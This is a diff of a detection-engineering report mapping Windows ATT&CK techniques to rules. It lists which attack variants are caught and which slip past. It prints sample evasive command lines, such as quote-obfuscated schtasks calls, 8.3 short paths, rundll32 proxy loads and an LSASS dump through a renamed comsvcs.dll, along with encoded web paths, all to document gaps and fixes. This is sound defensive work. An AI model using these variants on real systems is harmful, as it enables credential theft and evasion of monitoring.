+- [invoke-obfuscation](https://github.com/danielbohannon/Invoke-Obfuscation): D. Bohannon, Invoke-Obfuscation (2016) - token obfuscation with ticks inside command names and arguments
+- [encoded-command](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_powershell_exe?view=powershell-5.1): Microsoft Learn, about_PowerShell_exe (-EncodedCommand accepts a Base64-encoded string version of a command, UTF-16LE)
+- [frombase64](https://learn.microsoft.com/dotnet/api/system.convert.frombase64string): .NET Convert.FromBase64String (tab, line feed, carriage return and space are ignored anywhere; up to two trailing '=')
 
 ## T1053.005 Scheduled Task Created With Suspicious Action
 
@@ -225,6 +420,8 @@ Sources:
 |---|---|---|
 | Task whose action starts PowerShell | fires | **proven** for every event |
 | cmd with another spacing or switch | known gap | slips past (event below) |
+| Quoted part inside an argument | known gap | slips past (event below) |
+| ProgramData by its 8.3 short name | known gap | slips past (event below) |
 
 Events found, each replayed through the engine and checked against its variant:
 
@@ -235,10 +432,26 @@ CommandLine: schtasks.exe /create /tn Upd /tr "cmd /k calc.exe" /sc once /st 03:
 Image:       C:\Windows\System32\schtasks.exe
 ```
 
+*Quoted part inside an argument*
+
+```text
+CommandLine: schtasks.exe /cr"eate" /tn Upd /tr power"shell -w hidden -f C:\ProgramData\u.ps1" /sc onlogon
+Image:       C:\Windows\System32\schtasks.exe
+```
+
+*ProgramData by its 8.3 short name*
+
+```text
+CommandLine: schtasks.exe /create /tn Upd /tr C:\PROGRA~3\upd\u.exe /sc onlogon
+Image:       C:\Windows\System32\schtasks.exe
+```
+
 <details><summary>Why each variant, the gaps and the planned fixes</summary>
 
 - **Task whose action starts PowerShell.** The action of a task created or changed with schtasks names powershell.exe or pwsh.exe, in any letter case.
 - **cmd with another spacing or switch.** cmd carries out a command after /c, after /k [[cmd](https://learn.microsoft.com/windows-server/administration/windows-commands/cmd)], and after /r, which is the same as /c [[cmd-r](https://www.oreilly.com/library/view/microsoft-windows-desktop/0735618984/apes02.html)]; blanks between cmd and the switch, more than one or none at all, change nothing [[dosfuscation](https://www.exploit-db.com/docs/44347)]. *Gap:* The rule looks for the text 'cmd /c' and 'cmd.exe /c', with exactly one blank and only that switch. *Fix:* Read the interpreter with any number of blanks and any of the three switches, as cmd(\.exe)?"?\s*/[ckr].
+- **Quoted part inside an argument.** schtasks reads its arguments after the C runtime has split the command line and dropped the quotes [[crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments)], so /cr"eate" reaches it as /create and power"shell" as powershell; the quotes stay in the logged command line and change nothing at run time [[dosfuscation](https://www.exploit-db.com/docs/44347)]. Run on a lab host, schtasks answered /qu""ery, /qu"ery" and "/query" as it answers /query (detect/evasion/programs.yml). *Gap:* The rule allows a quote only around a whole switch, and reads the names of interpreters and folders as unbroken text. *Fix:* Remove the quotes from the command line before matching (a normalized field), or allow a quote between the letters of the switch and of every name the rule reads.
+- **ProgramData by its 8.3 short name.** A folder with a long name also answers to an 8.3 alias [[short-names](https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file)]: ProgramData is PROGRA~ and a digit the volume gave it, and a task whose action is a path through the alias starts the same program. *Gap:* The rule reads the folders any user can write by their long names. *Fix:* Program Files answers to the same letters with another digit, so the text cannot tell a folder users write from one they cannot. Read any alias in the command line that creates or changes a task: a person and a current installer write long names, an old installer that writes Program Files short is the price, and a shadow carries it.
 
 </details>
 
@@ -246,7 +459,9 @@ Sources:
 
 - [cmd](https://learn.microsoft.com/windows-server/administration/windows-commands/cmd): Microsoft Learn, cmd (/c carries out the command and exits, /k carries it out and keeps the command processor running)
 - [cmd-r](https://www.oreilly.com/library/view/microsoft-windows-desktop/0735618984/apes02.html): Microsoft Windows XP Professional Resource Kit, cmd options (for compatibility, /r is the same as /c)
-- [dosfuscation](https://www.exploit-db.com/docs/44347): D. Bohannon, DOSfuscation (2018) - extra white space, and none, between cmd and its switch run the same command
+- [dosfuscation](https://www.exploit-db.com/docs/44347): D. Bohannon, DOSfuscation (2018) - extra white space, and none, between cmd and its switch run the same command; double quotes inside arguments change nothing at run time and stay in the logged command line
+- [crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments): Microsoft Learn, Parsing C command-line arguments (how wmain's argv is split; a quoted string can sit inside an argument)
+- [short-names](https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file): Microsoft Learn, Naming Files, Paths, and Namespaces - Short vs. Long Names (a long name also has an 8.3 alias with a tilde and a digit, and either opens the file)
 
 ## T1059.001 PowerShell Execution With Encoded Command
 
@@ -424,6 +639,100 @@ Sources:
 - [attack-password-cracking](https://attack.mitre.org/techniques/T1110/002/): MITRE ATT&CK, T1110.002 Brute Force: Password Cracking (done offline, outside the reach of the target network)
 - [attack-kerberoasting](https://attack.mitre.org/techniques/T1558/003/): MITRE ATT&CK, T1558.003 Kerberoasting (a service ticket is requested and cracked offline for the service account's password)
 
+## T1218.011 Rundll32 Proxy Execution From Suspicious Context
+
+**Behaviour.** rundll32.exe, under its own name or a copy's, is started to run code for someone else: a script through a protocol handler, a DLL from a place any user can write or straight from a share, an export of a Windows library that starts another program or opens whatever path it is handed, the MiniDump export of comsvcs.dll, or with no argument at all as a host to inject into.
+
+[`T1218.011_rundll32_suspicious_execution`](../detect/detections/T1218.011_rundll32_suspicious_execution/) · [spec](../detect/detections/T1218.011_rundll32_suspicious_execution/behavior.yml) · [rule](../detect/detections/T1218.011_rundll32_suspicious_execution/rule.yml)
+
+| Variant | Expected | Result |
+|---|---|---|
+| A script through a protocol handler | fires | **proven** for every event |
+| A DLL in a folder any user can write | fires | **proven** for every event |
+| The MiniDump export of comsvcs.dll by its name | fires | **proven** for every event |
+| The MiniDump export of comsvcs.dll by its number | fires | **proven** for every event |
+| rundll32 with no argument | fires | **proven** for every event |
+| An export that starts another program | fires | **proven** for every event |
+| A shell handler handed a path or a URL | fires | **proven** for every event |
+| A DLL straight from a share | fires | **proven** for every event |
+| A DLL in the root of a user's profile | fires | **proven** for every event |
+| A copy of rundll32 under another name | fires | **proven** for every event |
+| An INF section run through a setup export | known gap | slips past (event below) |
+| A DLL in a Windows folder users can write | known gap | slips past (event below) |
+| A COM class started by its identifier | known gap | slips past (event below) |
+| A copy of comsvcs.dll under another name | known gap | slips past (event below) |
+| ProgramData by its 8.3 short name | known gap | slips past (event below) |
+
+Events found, each replayed through the engine and checked against its variant:
+
+*An INF section run through a setup export*
+
+```text
+CommandLine: rundll32.exe advpack.dll,LaunchINFSection C:\Windows\Tasks\t.inf,DefaultInstall_SingleUser,1,
+Image:       C:\Windows\System32\rundll32.exe
+```
+
+*A DLL in a Windows folder users can write*
+
+```text
+CommandLine: rundll32.exe C:\Windows\Tasks\x.dll,Start
+Image:       C:\Windows\System32\rundll32.exe
+```
+
+*A COM class started by its identifier*
+
+```text
+CommandLine: rundll32.exe -sta {fcc2867c-69ea-4d85-8058-7c214e611c97}
+Image:       C:\Windows\System32\rundll32.exe
+```
+
+*A copy of comsvcs.dll under another name*
+
+```text
+CommandLine: rundll32.exe C:\Intel\c.dll,#24 624 C:\Intel\l.dmp full
+Image:       C:\Windows\System32\rundll32.exe
+```
+
+*ProgramData by its 8.3 short name*
+
+```text
+CommandLine: rundll32.exe C:\PROGRA~3\wu.dll,DllMain
+Image:       C:\Windows\System32\rundll32.exe
+```
+
+<details><summary>Why each variant, the gaps and the planned fixes</summary>
+
+- **A script through a protocol handler.** rundll32 handed javascript: or vbscript: loads mshtml and runs the script that follows through RunHTMLApplication, with no file on the host [[attack-rundll32](https://attack.mitre.org/techniques/T1218/011/), [lolbas-rundll32](https://lolbas-project.github.io/lolbas/Binaries/Rundll32/)].
+- **A DLL in a folder any user can write.** The library is loaded from AppData, ProgramData, the Public profile, the Windows temporary folder or a Downloads folder, where an ordinary user can put a file [[attack-rundll32](https://attack.mitre.org/techniques/T1218/011/)]. Windows takes either separator in the path.
+- **The MiniDump export of comsvcs.dll by its name.** The MiniDump export of comsvcs.dll writes the memory of a process, LSASS among them, to a file [[attack-rundll32](https://attack.mitre.org/techniques/T1218/011/)].
+- **The MiniDump export of comsvcs.dll by its number.** An export can be named by its number [[attack-rundll32](https://attack.mitre.org/techniques/T1218/011/)], and MiniDump is the 24th of comsvcs.dll. rundll32 keeps the low 16 bits of the number and ignores whatever follows its digits: on a lab host #24x, #24.5, #+24x, #65560x, #131096, #16777240, #4294967320, #-65512 and #-4294967272 each wrote the dump that #24 writes, and #240 wrote none (purple/evasion_board/azure-20261211-rundll32). No list of numbers holds them all, so the rule reads any number after # beside comsvcs.
+- **rundll32 with no argument.** A rundll32 that was given nothing to load does nothing of its own; it is started that way as a host for code injected into it [[attack-rundll32](https://attack.mitre.org/techniques/T1218/011/)].
+- **An export that starts another program.** RouteTheCall of zipfldr.dll, RegisterOCX of advpack.dll and LaunchApplication of pcwutl.dll start the program or load the library they are handed [[lolbas-rundll32](https://lolbas-project.github.io/lolbas/Binaries/Rundll32/)].
+- **A shell handler handed a path or a URL.** ShellExec_RunDLL of shell32.dll and FileProtocolHandler and OpenURL of url.dll pass whatever they are given to the shell, which opens it with the program registered for it [[lolbas-rundll32](https://lolbas-project.github.io/lolbas/Binaries/Rundll32/)].
+- **A DLL straight from a share.** The library is named by a UNC path and loaded over SMB or WebDAV without being copied to the host first [[lolbas-rundll32](https://lolbas-project.github.io/lolbas/Binaries/Rundll32/)].
+- **A DLL in the root of a user's profile.** A library, control panel item or OCX sits directly in a profile folder, where its owner can write and nothing is installed [[attack-rundll32](https://attack.mitre.org/techniques/T1218/011/)].
+- **A copy of rundll32 under another name.** A copy of rundll32.exe under another file name keeps the name it was built with in its version resource, which the process record carries as OriginalFileName [[attack-rundll32](https://attack.mitre.org/techniques/T1218/011/)].
+- **An INF section run through a setup export.** LaunchINFSection of advpack.dll and of ieadvpack.dll, InstallHinfSection of setupapi.dll and SetupInfObjectInstallAction of syssetup.dll run a section of an INF file [[launchinfsection](https://learn.microsoft.com/en-us/previous-versions/windows/internet-explorer/ie-developer/platform-apis/gg441316(v=vs.85)), [installhinfsection](https://learn.microsoft.com/windows/win32/api/setupapi/nf-setupapi-installhinfsectiona)], and a section can name a script component to fetch and run or a command to start [[inf-sct](https://bohops.com/2018/02/26/leveraging-inf-sct-fetch-execute-techniques-for-bypass-evasion-persistence/), [splunk-inf-exports](https://research.splunk.com/endpoint/1ef5dab0-e1f1-495d-a272-d134583c10b1/)]. *Gap:* The rule names three exports that start a program and none of the four that run an INF section: a product's own setup installs its INF this way from Program Files, and Windows from its INF store. *Fix:* Read these exports unless the path handed to LaunchINFSection starts under Program Files or in the Windows INF store and holds no dot before its .inf. Only an administrator writes there.
+- **A DLL in a Windows folder users can write.** A few folders under Windows let an ordinary user create files: Tasks, tracing, Registration\CRMLog and System32\spool\drivers\color among them [[writable-windows-folders](https://github.com/api0cradle/UltimateAppLockerByPassList/blob/master/Generic-AppLockerbypasses.md)]. A library dropped there is loaded like one from the Public profile. *Gap:* The rule names five folders a user can write and these are not among them. *Fix:* Read these folders too. Nothing loads a library from them in ordinary work.
+- **A COM class started by its identifier.** rundll32 -sta, or /sta, followed by a class identifier or a programmatic identifier loads the binary registered for that class; a class registered or hijacked under the user's own hive runs with no DLL path on the command line [[com-sta](https://bohops.com/2018/06/28/abusing-com-registry-structure-clsid-localserver32-inprocserver32/), [lolbas-rundll32](https://lolbas-project.github.io/lolbas/Binaries/Rundll32/)]. *Gap:* The command line names no library, no export and no folder; the rule reads all three and nothing else. *Fix:* Read the switch itself. Windows does not start its own classes this way.
+- **A copy of comsvcs.dll under another name.** The library is copied under another name and its MiniDump export called from the copy, by name or by number, so that the command line no longer holds the word a detection reads [[comsvcs-renamed](https://www.elastic.co/guide/en/security/current/potential-credential-access-via-renamed-com-services-dll.html)]. *Gap:* The rule knows the library by its name on the command line, and a copy's name is the caller's. *Fix:* Nothing on the command line tells a copy from any other library. The copy's original name is in the image-load record (Sysmon event 7), and the dump's read of LSASS in the access record that T1003.001_lsass_memory_access reads.
+- **ProgramData by its 8.3 short name.** A folder with a long name also answers to an 8.3 alias [[short-names](https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file)]: ProgramData is PROGRA~ and a digit the volume gave it, and a path through the alias loads the same file. *Gap:* The rule reads the folders any user can write by their long names. *Fix:* Program Files answers to the same letters with another digit, so the text cannot tell a folder users write from one they cannot. Read any alias in a path handed to rundll32: a person and a current installer write long names, an old installer that writes Program Files short is the price, and a shadow carries it.
+
+</details>
+
+Sources:
+
+- [attack-rundll32](https://attack.mitre.org/techniques/T1218/011/): MITRE ATT&CK T1218.011, System Binary Proxy Execution - Rundll32 (script handlers, exports by ordinal, Control_RunDLL, DLLs from user-writable folders)
+- [lolbas-rundll32](https://lolbas-project.github.io/lolbas/Binaries/Rundll32/): LOLBAS, Rundll32.exe (script protocol handlers, a DLL from a share, shell32 and url.dll handlers, a COM class by its identifier with -sta)
+- [launchinfsection](https://learn.microsoft.com/en-us/previous-versions/windows/internet-explorer/ie-developer/platform-apis/gg441316(v=vs.85)): Microsoft Learn, LaunchINFSection function (advpack.dll launches a section of an .inf file and can be called with Rundll32.exe from the command line)
+- [installhinfsection](https://learn.microsoft.com/windows/win32/api/setupapi/nf-setupapi-installhinfsectiona): Microsoft Learn, InstallHinfSection function (an entry point of setupapi.dll that runs a section of an .inf file through Rundll32.exe)
+- [inf-sct](https://bohops.com/2018/02/26/leveraging-inf-sct-fetch-execute-techniques-for-bypass-evasion-persistence/): bohops, Leveraging INF-SCT Fetch & Execute Techniques For Bypass, Evasion, & Persistence (2018) - InstallHinfSection of setupapi.dll and LaunchINFSection of advpack.dll launch a script component named in an INF file
+- [splunk-inf-exports](https://research.splunk.com/endpoint/1ef5dab0-e1f1-495d-a272-d134583c10b1/): Splunk Threat Research, Windows Application Whitelisting Bypass Attempt via Rundll32 (advpack, ieadvpack, syssetup and setupapi with LaunchINFSection, InstallHinfSection and SetupInfObjectInstallAction)
+- [com-sta](https://bohops.com/2018/06/28/abusing-com-registry-structure-clsid-localserver32-inprocserver32/): bohops, Abusing the COM Registry Structure - CLSID, LocalServer32, & InprocServer32 (2018) - rundll32.exe -sta {CLSID}, or /sta, loads the binary a class identifier refers to
+- [writable-windows-folders](https://github.com/api0cradle/UltimateAppLockerByPassList/blob/master/Generic-AppLockerbypasses.md): api0cradle, UltimateAppLockerByPassList - Generic AppLocker bypasses (folders under Windows that ordinary users can write by default)
+- [comsvcs-renamed](https://www.elastic.co/guide/en/security/current/potential-credential-access-via-renamed-com-services-dll.html): Elastic Security, Potential Credential Access via Renamed COM+ Services DLL (a renamed COMSVCS.DLL gets past detections that read the command line; the image-load record keeps its original name)
+- [short-names](https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file): Microsoft Learn, Naming Files, Paths, and Namespaces - Short vs. Long Names (a long name also has an 8.3 alias with a tilde and a digit, and either opens the file)
+
 ## T1547.001 Run Key Persistence Pointing to Suspicious Location
 
 **Behaviour.** A value is written under a Run or RunOnce key (Sysmon event 13) whose data starts a script interpreter, or points into a user-writable folder, or drops a binary straight into a user profile; the two signed-vendor autostarts the rule knows are left alone.
@@ -434,13 +743,24 @@ Sources:
 |---|---|---|
 | A Run key launching a script interpreter | fires | **proven** for every event |
 | A binary dropped straight into a user profile | fires | **proven** for every event |
+| ProgramData by its 8.3 short name | known gap | slips past (event below) |
 | OneDrive's own autostart | stays quiet | **proven** for every event |
 | Microsoft Teams' Squirrel updater | stays quiet | **proven** for every event |
+
+Events found, each replayed through the engine and checked against its variant:
+
+*ProgramData by its 8.3 short name*
+
+```text
+Details:      C:\PROGRA~3\upd\updater.exe
+TargetObject: HKLM\Software\Microsoft\Windows\CurrentVersion\Run\Updater
+```
 
 <details><summary>Why each variant, the gaps and the planned fixes</summary>
 
 - **A Run key launching a script interpreter.** Logon persistence most often runs an interpreter from the Run key, which the rule lists by name (PowerShell, pwsh, mshta, wscript, cscript, rundll32, regsvr32, cmd /c) [[run-keys](https://learn.microsoft.com/en-us/windows/desktop/SetupApi/run-and-runonce-registry-keys), [mitre](https://attack.mitre.org/techniques/T1547/001/)]. The two signed-vendor exclusions are excluded here, because their filters read the whole value and a crafted user name could otherwise place "powershell" inside an OneDrive-shaped path.
 - **A binary dropped straight into a user profile.** A value whose data is an executable or script placed directly in a profile folder (C:\Users\<name>\<file>.exe) is caught by the profile-root branch [[mitre](https://attack.mitre.org/techniques/T1547/001/)]; the vendor exclusions sit deeper under AppData\Local\Microsoft, so a profile-root drop is never one of them.
+- **ProgramData by its 8.3 short name.** A folder with a long name also answers to an 8.3 alias [[short-names](https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file)]: ProgramData is PROGRA~ and a digit the volume gave it, and a Run value whose data is a path through the alias starts the same program at logon [[run-keys](https://learn.microsoft.com/en-us/windows/desktop/SetupApi/run-and-runonce-registry-keys)]. *Gap:* The rule reads the folders any user can write by their long names. *Fix:* Program Files answers to the same letters with another digit, so the text cannot tell a folder users write from one they cannot. Read any alias in the data of a Run value: a person and a current installer write long names, an old installer that writes Program Files short is the price, and a shadow carries it.
 - **OneDrive's own autostart.** OneDrive registers its signed client under the Run key at every sign-in; this is normal. *Why quiet:* filter_onedrive excludes exactly OneDrive.exe under the user's AppData\Local\Microsoft\OneDrive folder, with nothing appended but an optional /background.
 - **Microsoft Teams' Squirrel updater.** The Teams machine-wide installer registers Squirrel's Update.exe to start Teams at logon. *Why quiet:* filter_teams excludes exactly Update.exe under AppData\Local\Microsoft\Teams starting Teams.exe; any other binary under that folder still alerts.
 
@@ -451,6 +771,7 @@ Sources:
 - [run-keys](https://learn.microsoft.com/en-us/windows/desktop/SetupApi/run-and-runonce-registry-keys): Microsoft Learn, Run and RunOnce Registry Keys (HKLM/HKCU ...\CurrentVersion\Run and RunOnce start a program at logon)
 - [mitre](https://attack.mitre.org/techniques/T1547/001/): MITRE ATT&CK, T1547.001 Boot or Logon Autostart Execution - Registry Run Keys / Startup Folder
 - [sysmon13](https://isc.sans.edu/diary/28558): SANS ISC, Sysmon's RegistryEvent (Value Set) - event 13 carries TargetObject (the value) and Details (its data)
+- [short-names](https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file): Microsoft Learn, Naming Files, Paths, and Namespaces - Short vs. Long Names (a long name also has an 8.3 alias with a tilde and a digit, and either opens the file)
 
 ## T1552.001 Deception - Honey Credentials File Opened
 
@@ -538,6 +859,153 @@ Sources:
 - [event-4769](https://learn.microsoft.com/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4769): Microsoft Learn, 4769(S, F) A Kerberos service ticket was requested (encryption types 0x1, 0x3, 0x11, 0x12, 0x17, 0x18; status 0x0)
 - [attack-kerberoasting](https://attack.mitre.org/techniques/T1558/003/): MITRE ATT&CK, T1558.003 Kerberoasting
 
+## T1569.002 Suspicious Service Installation (PsExec-style / Command Services)
+
+**Behaviour.** The Service Control Manager records a new service (System event 7045) installed to run a command on the host or to start a program that was dropped there: the service's command is the command interpreter or PowerShell, or its program is a remote-execution tool's own service component in the Windows folder, or it sits in a folder any user can write or is started over the ADMIN$ share.
+
+[`T1569.002_suspicious_service_installation`](../detect/detections/T1569.002_suspicious_service_installation/) · [spec](../detect/detections/T1569.002_suspicious_service_installation/behavior.yml) · [rule](../detect/detections/T1569.002_suspicious_service_installation/rule.yml)
+
+| Variant | Expected | Result |
+|---|---|---|
+| The command interpreter as the service's command | fires | **proven** for every event |
+| PowerShell as the service's command | fires | **proven** for every event |
+| A remote-execution tool under its own service name | fires | **proven** for every event |
+| Impacket psexec with the names it makes up | fires | **proven** for every event |
+| A program in a folder any user can write, or started over ADMIN$ | fires | **proven** for every event |
+| A remote-execution tool told which names to use | known gap | slips past (event below) |
+| A program copied into System32 and installed under a name of the caller's | known gap | slips past (event below) |
+| ProgramData by its 8.3 short name | known gap | slips past (event below) |
+| Defender's own kernel driver | stays quiet | **proven** for every event |
+
+Events found, each replayed through the engine and checked against its variant:
+
+*A remote-execution tool told which names to use*
+
+```text
+EventID:       7045
+ImagePath:     %SystemRoot%\WinSystemHelper.exe
+Provider_Name: Service Control Manager
+ServiceName:   WinSystemHelper
+```
+
+*A program copied into System32 and installed under a name of the caller's*
+
+```text
+EventID:       7045
+ImagePath:     C:\Windows\System32\wintelsvc.exe
+Provider_Name: Service Control Manager
+ServiceName:   WinTelemetrySvc
+```
+
+*ProgramData by its 8.3 short name*
+
+```text
+EventID:       7045
+ImagePath:     C:\PROGRA~3\upd\svc.exe
+Provider_Name: Service Control Manager
+ServiceName:   UpdSvc
+```
+
+<details><summary>Why each variant, the gaps and the planned fixes</summary>
+
+- **The command interpreter as the service's command.** A service whose command is cmd or %COMSPEC% runs whatever follows /c as SYSTEM and needs no file on the host [[cmd](https://learn.microsoft.com/windows-server/administration/windows-commands/cmd)]; it is how a command is run through the service control manager with nothing dropped [[attack-service-execution](https://attack.mitre.org/techniques/T1569/002/)].
+- **PowerShell as the service's command.** The service's command is Windows PowerShell or PowerShell 7 with its script on the command line, which again leaves no file on the host [[attack-service-execution](https://attack.mitre.org/techniques/T1569/002/)].
+- **A remote-execution tool under its own service name.** PsExec installs its service component as PSEXESVC unless it is told another name [[psexec](https://learn.microsoft.com/sysinternals/downloads/psexec)]; PAExec, RemCom and CSExec, which work the same way, install theirs under names that start with PAExec, RemComSvc and csexecsvc. Each drops the component into the Windows folder through ADMIN$.
+- **Impacket psexec with the names it makes up.** Impacket's psexec uploads its service component through ADMIN$ under eight random letters and installs it under a random service name when it is given neither [[impacket-psexec](https://github.com/fortra/impacket/blob/master/examples/psexec.py)].
+- **A program in a folder any user can write, or started over ADMIN$.** The service starts an executable from a temporary folder, a user's AppData or Downloads, ProgramData or the Public profile, or names it by its path on an ADMIN$ share; no product installs its service there.
+- **A remote-execution tool told which names to use.** PsExec creates its service under the name given with -r [[psexec](https://learn.microsoft.com/sysinternals/downloads/psexec)], and Impacket's psexec takes the service name and the name of the uploaded executable as options [[impacket-psexec](https://github.com/fortra/impacket/blob/master/examples/psexec.py)]. The component still lands in the Windows folder through ADMIN$; only its names are the caller's. Three services installed that way on a lab host were read by the shadow and not by the rule (purple/evasion_board/azure-20261210-service). *Gap:* The rule knows these tools by their default service names, and Impacket's executable by its eight random letters. *Fix:* Read any executable a new service starts directly from the Windows folder, whatever its name; the system's own services live in System32 and products install theirs under Program Files.
+- **A program copied into System32 and installed under a name of the caller's.** sc.exe takes a remote server and any path as the new service's program [[attack-service-execution](https://attack.mitre.org/techniques/T1569/002/)], and an administrator of the target can first copy that program anywhere on it over an administrative share. Placed in System32, it sits where the system's own services are. *Gap:* Nothing in the record sets it apart from a service of Windows itself; the name and the file are the caller's. *Fix:* No pattern over one 7045 record closes it. A first-seen service name or program per host does, and so does the file's creation in System32 over the network (Sysmon event 11 by the System process).
+- **ProgramData by its 8.3 short name.** A folder with a long name also answers to an 8.3 alias [[short-names](https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file)]: ProgramData is PROGRA~ and a digit the volume gave it, and a service whose command is a path through the alias starts the same program. *Gap:* The rule reads the folders any user can write by their long names. *Fix:* Program Files answers to the same letters with another digit, so the text cannot tell a folder users write from one they cannot. Read any alias in a new service's command: a person and a current installer write long names, an old installer that writes Program Files short is the price, and a shadow carries it.
+- **Defender's own kernel driver.** Defender installs its kernel drivers as services from its Definition Updates and Platform folders under ProgramData, which only Defender and SYSTEM can write [[otrf-defender-driver](https://github.com/OTRF/Security-Datasets)]. *Why quiet:* filter_defender_driver leaves out a .sys file two folders below either of them, each part a plain name with no blank, quote or slash, so a command line cannot be written to fit it. One that fitted the filter as it stood (it started under the Platform folder, climbed out with forward slashes and ended in .sys) was started by Windows on a lab host and ran cmd.exe (purple/evasion_board/azure-20261210-service).
+
+</details>
+
+Sources:
+
+- [attack-service-execution](https://attack.mitre.org/techniques/T1569/002/): MITRE ATT&CK T1569.002, Service Execution (commands and payloads run through the service control manager; PsExec and sc.exe take a remote server)
+- [cmd](https://learn.microsoft.com/windows-server/administration/windows-commands/cmd): Microsoft Learn, cmd (/c carries out the command and exits)
+- [psexec](https://learn.microsoft.com/sysinternals/downloads/psexec): Microsoft Learn, Sysinternals PsExec (-r gives the name of the remote service to create)
+- [otrf-defender-driver](https://github.com/OTRF/Security-Datasets): OTRF Security Datasets, empire_schtasks_creation_execution_elevated_user (a host's record of Defender installing its MpKslDrv driver from its Definition Updates folder)
+- [impacket-psexec](https://github.com/fortra/impacket/blob/master/examples/psexec.py): Impacket, examples/psexec.py (-service-name and -remote-binary-name; a random service name and a random eight-letter executable when they are not given, uploaded through ADMIN$)
+- [short-names](https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file): Microsoft Learn, Naming Files, Paths, and Namespaces - Short vs. Long Names (a long name also has an 8.3 alias with a tilde and a digit, and either opens the file)
+
+## T1595.003 Deception - Decoy Web Path Requested
+
+**Behaviour.** A client asks the web server for a decoy path, a route published only where someone mapping the server looks and that nothing of the application uses. The server logs one record per request with the path as the client sent it (cs-uri-stem) and the client's address (c-ip). Any request for the path or for a name under it, from a client other than the authorised scanner, is the signal, whatever its method, its status or its user agent. A server routes a request by the path it has normalised, so the same route can be asked for under other spellings, and the log keeps each as it was sent.
+
+[`T1595.003_decoy_web_path_request`](../detect/detections/T1595.003_decoy_web_path_request/) · [spec](../detect/detections/T1595.003_decoy_web_path_request/behavior.yml) · [rule](../detect/detections/T1595.003_decoy_web_path_request/rule.yml)
+
+| Variant | Expected | Result |
+|---|---|---|
+| The decoy path requested as it is published | fires | **proven** for every event |
+| The authorised scanner crawling the decoy path | stays quiet | **proven** for every event |
+| Characters of the path percent-encoded | known gap | slips past (event below) |
+| Empty segments and self-references in the path | known gap | slips past (event below) |
+| A detour through one segment and back | known gap | slips past (event below) |
+| Those spellings together | known gap | slips past (event below) |
+| A detour two segments deep | known gap | slips past (event below) |
+
+Events found, each replayed through the engine and checked against its variant:
+
+*Characters of the path percent-encoded*
+
+```text
+c-ip:        10.0.0.33
+cs-uri-stem: /api/v1/%62ackup
+```
+
+*Empty segments and self-references in the path*
+
+```text
+c-ip:        10.0.0.33
+cs-uri-stem: //api/v1/backup
+```
+
+*A detour through one segment and back*
+
+```text
+c-ip:        10.0.0.33
+cs-uri-stem: /x7/../api/v1/backup
+```
+
+*Those spellings together*
+
+```text
+c-ip:        10.0.0.33
+cs-uri-stem: //api/v1/./x7/%2e%2E/%62ackup
+```
+
+*A detour two segments deep*
+
+```text
+c-ip:        10.0.0.33
+cs-uri-stem: /api/v1/a/b/../../backup
+```
+
+<details><summary>Why each variant, the gaps and the planned fixes</summary>
+
+- **The decoy path requested as it is published.** robots.txt names the path so that crawlers stay out [[rfc9309](https://www.rfc-editor.org/rfc/rfc9309)], which makes it a list of places to look for someone mapping the server [[attack-victim-websites](https://attack.mitre.org/techniques/T1594/)]; content-discovery tools also guess such names from wordlists [[attack-wordlist-scanning](https://attack.mitre.org/techniques/T1595/003/)]. The server writes the request line's path into the log [[apache-combined](https://httpd.apache.org/docs/2.4/logs.html#combined)]. Nothing else asks for the path [[d3fend-decoy-network-resource](https://d3fend.mitre.org/technique/d3f:DecoyNetworkResource/)].
+- **The authorised scanner crawling the decoy path.** The lab's vulnerability scanner requests every path it can reach on its schedule [[apache-combined](https://httpd.apache.org/docs/2.4/logs.html#combined)]. *Why quiet:* The scanner's single address is filtered, a documented tuning.
+- **Characters of the path percent-encoded.** A letter, digit, hyphen, dot, underscore or tilde written as its percent escape names the same path [[rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2)]; the server decodes it before it routes the request [[nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location)] and the log keeps the escape [[apache-combined](https://httpd.apache.org/docs/2.4/logs.html#combined)]. A scanner writes paths this way on request [[nikto-evasion](https://cirt.net/nikto2-docs/options.html)]. *Gap:* The rule compares the path with the text of the decoy path, and an escape is other text. *Fix:* A second rule that reads each character as itself or as its escape (the shadow path_spelled_another_way), or a log field that holds the path the server routed.
+- **Empty segments and self-references in the path.** A server merges a run of slashes into one [[apache-core](https://httpd.apache.org/docs/2.4/mod/core.html), [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location)] and drops a segment that is a single dot [[rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2), [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location)], so //api/v1/backup and /api/v1/./backup are routed as the decoy path while the log keeps what was sent [[apache-combined](https://httpd.apache.org/docs/2.4/logs.html#combined)]. A scanner inserts self-references on request [[nikto-evasion](https://cirt.net/nikto2-docs/options.html)]. The variant is every such spelling with no escape and no parent reference in it. *Gap:* The rule looks for the path at the start of the text, and the text starts otherwise. *Fix:* The same shadow, which reads any run of slashes and any self-reference where one slash stands.
+- **A detour through one segment and back.** A segment followed by a parent reference is removed before the request is routed [[rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2), [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location)], so /x7/../api/v1/backup is the decoy path. A scanner prepends a random segment this way on request [[nikto-evasion](https://cirt.net/nikto2-docs/options.html)]. The variant is every such spelling with no escape, no run of slashes and no self-reference in it. *Gap:* The rule looks for the path at the start of the text, and the text starts with the detour. *Fix:* The same shadow, which reads a detour through one segment of letters, digits, hyphens and underscores.
